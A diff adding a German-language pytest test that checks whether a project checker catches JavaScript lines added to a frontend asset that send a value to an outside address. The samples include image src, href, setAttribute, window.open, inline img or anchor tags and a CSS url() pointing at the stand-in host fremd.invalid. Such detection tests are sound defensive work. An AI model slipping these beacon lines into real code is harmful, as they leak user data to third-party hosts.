@@ -1558,6 +1558,30 @@ def test_w16_z5_pfade_fest(pruefer, tmp_path):
         assert not pruefer.z5_abo_ausnahme(tmp_path), zusatz
 
 
+def test_w16_z5_weitere_netzwege_fallen_auf(pruefer, tmp_path):
+    # Nachbar: test_w16_z5_regel_ohne_fingerabdruck prueft Skript-Netzwege, nicht
+    # Adressen, die der Browser beim Laden oder Oeffnen selbst abruft.
+    pfade = ('tools/cockpit/assets/abo_eingabe.js', 'tools/cockpit/glance.yml',
+             'scripts/cockpit_abo_dienst.py')
+    for rel in pfade:
+        p = tmp_path / rel
+        p.parent.mkdir(parents=True, exist_ok=True)
+        p.write_text((pruefer.ROOT / rel).read_text(encoding='utf-8'), encoding='utf-8')
+    js = tmp_path / pfade[0]
+    original = js.read_text(encoding='utf-8')
+    assert pruefer.z5_abo_ausnahme(tmp_path)
+    ziel = "'http://fremd.invalid/?' + st.summe"
+    for zusatz in ('new Image();', f'bild.src = {ziel};', f'bild.src += {ziel};',
+                   f'verweis.href = {ziel};', f"bild['src'] = {ziel};",
+                   f"bild.setAttribute('src', {ziel});", f"v.setAttribute('href', {ziel});",
+                   f'window.open({ziel});', f'open({ziel});',
+                   'const v = `<img src="http://fremd.invalid/">`;',
+                   'const v = `<a HREF = http://fremd.invalid/>x</a>`;',
+                   'const v = `<i style="background:url(http://fremd.invalid/)"></i>`;'):
+        js.write_text(original + '\n' + zusatz, encoding='utf-8')
+        assert not pruefer.z5_abo_ausnahme(tmp_path), zusatz
+
+
 def test_z5_liste_aller_gelesenen_knopfe_und_unbekannter_laut(pruefer, tmp_path):
     f = pruefer.z5_funde(pruefer.ROOT)
     # W14 E6: zwölf bisherige Fundzeilen + eigene Zähler-Bedienzeile (Alle auf/zu).
